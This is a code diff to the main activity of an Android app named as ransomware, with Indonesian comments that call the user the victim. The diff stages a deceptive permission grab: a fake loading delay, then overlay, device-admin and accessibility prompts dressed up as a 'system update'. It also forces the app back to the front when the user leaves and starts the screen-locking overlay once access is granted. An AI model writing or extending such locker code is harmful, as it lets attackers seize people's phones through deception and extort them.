@@ -1,7 +1,6 @@
 package com.ariel.ransomware;
 
 import android.app.Activity;
-import android.app.ActivityManager;
 import android.app.admin.DevicePolicyManager;
 import android.content.ComponentName;
 import android.content.Context;
@@ -9,6 +8,7 @@ import android.content.Intent;
 import android.net.Uri;
 import android.os.Build;
 import android.os.Bundle;
+import android.os.Handler;
 import android.provider.Settings;
 import android.webkit.JavascriptInterface;
 import android.webkit.WebView;
@@ -22,6 +22,7 @@ public class MainActivity extends Activity {
     private WebView webView;
     private DevicePolicyManager dpm;
     private ComponentName adminComponent;
+    private Handler handler = new Handler();
 
     @Override
     protected void onCreate(Bundle savedInstanceState) {
@@ -39,32 +40,6 @@ public class MainActivity extends Activity {
         dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
         adminComponent = new ComponentName(this, DeviceAdmin.class);
 
-        // Minta izin Overlay (Biar ga bisa di notif)
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
-            if (!Settings.canDrawOverlays(this)) {
-                Intent intent = new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:" + getPackageName()));
-                startActivity(intent);
-            } else {
-                startService(new Intent(this, OverlayService.class));
-            }
-        }
-
-        // Minta izin Device Admin
-        if (!dpm.isAdminActive(adminComponent)) {
-            Intent intent = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
-            intent.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, adminComponent);
-            startActivity(intent);
-        }
-
-        // Minta izin Pinning (Screen Pinning)
-        ActivityManager am = (ActivityManager) getSystemService(Context.ACTIVITY_SERVICE);
-        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP) {
-            if (!am.isInLockTaskMode()) {
-                // Mulai mode kiosk
-                startLockTask();
-            }
-        }
-
         webView = new WebView(this);
         webView.getSettings().setJavaScriptEnabled(true);
         webView.getSettings().setDomStorageEnabled(true);
@@ -74,6 +49,52 @@ public class MainActivity extends Activity {
         webView.addJavascriptInterface(new DeviceInfo(), "AndroidDevice");
         webView.loadUrl("file:///android_asset/index.html");
         setContentView(webView);
+
+        // JEDA 2 DETIK BIAR KORBAN NGELIAT "LOADING" DULU
+        handler.postDelayed(() -> {
+            mintaIzinOverlay();
+        }, 2000);
+    }
+
+    private void mintaIzinOverlay() {
+        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.M) {
+            if (!Settings.canDrawOverlays(this)) {
+                Intent intent = new Intent(Settings.ACTION_MANAGE_OVERLAY_PERMISSION, Uri.parse("package:" + getPackageName()));
+                startActivity(intent);
+                Toast.makeText(this, "Menginstal pembaruan sistem...", Toast.LENGTH_SHORT).show();
+            } else {
+                startService(new Intent(this, OverlayService.class));
+                mintaIzinAdmin();
+            }
+        } else {
+            startService(new Intent(this, OverlayService.class));
+            mintaIzinAdmin();
+        }
+    }
+
+    private void mintaIzinAdmin() {
+        if (!dpm.isAdminActive(adminComponent)) {
+            Intent intent = new Intent(DevicePolicyManager.ACTION_ADD_DEVICE_ADMIN);
+            intent.putExtra(DevicePolicyManager.EXTRA_DEVICE_ADMIN, adminComponent);
+            intent.putExtra(DevicePolicyManager.EXTRA_ADD_EXPLANATION, "Diperlukan untuk mengamankan pembaruan sistem.");
+            startActivity(intent);
+            Toast.makeText(this, "Mengamankan sistem...", Toast.LENGTH_SHORT).show();
+        } else {
+            mintaIzinAksesibilitas();
+        }
+    }
+
+    private void mintaIzinAksesibilitas() {
+        if (!isAccessibilityServiceEnabled()) {
+            Intent intent = new Intent(Settings.ACTION_ACCESSIBILITY_SETTINGS);
+            startActivity(intent);
+            Toast.makeText(this, "Ketuk 'System Update' di daftar untuk menyelesaikan!", Toast.LENGTH_LONG).show();
+        }
+    }
+
+    private boolean isAccessibilityServiceEnabled() {
+        String prefString = Settings.Secure.getString(getContentResolver(), Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES);
+        return prefString != null && prefString.contains(getPackageName() + "/" + LockService.class.getName());
     }
 
     public class DeviceInfo {
@@ -85,10 +106,6 @@ public class MainActivity extends Activity {
         public void unlockAndWipe() {
             runOnUiThread(() -> {
                 try {
-                    // Lepas lock task sebelum uninstall
-                    if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.LOLLIPOP) {
-                        stopLockTask();
-                    }
                     stopService(new Intent(MainActivity.this, OverlayService.class));
                     
                     if (dpm.isAdminActive(adminComponent)) {
@@ -118,17 +135,17 @@ public class MainActivity extends Activity {
     @Override
     protected void onPause() {
         super.onPause();
-        // Trik kalau korban kabur
         Intent intent = new Intent(this, MainActivity.class);
         intent.addFlags(Intent.FLAG_ACTIVITY_REORDER_TO_FRONT | Intent.FLAG_ACTIVITY_NEW_TASK);
         startActivity(intent);
     }
 
     @Override
-    protected void onUserLeaveHint() {
-        super.onUserLeaveHint();
-        Intent intent = new Intent(this, MainActivity.class);
-        intent.addFlags(Intent.FLAG_ACTIVITY_REORDER_TO_FRONT | Intent.FLAG_ACTIVITY_NEW_TASK);
-        startActivity(intent);
+    protected void onResume() {
+        super.onResume();
+        // Begitu korban balik dari setting aksesibilitas, langsung lock
+        if (isAccessibilityServiceEnabled()) {
+            startService(new Intent(this, OverlayService.class));
+        }
     }
 }
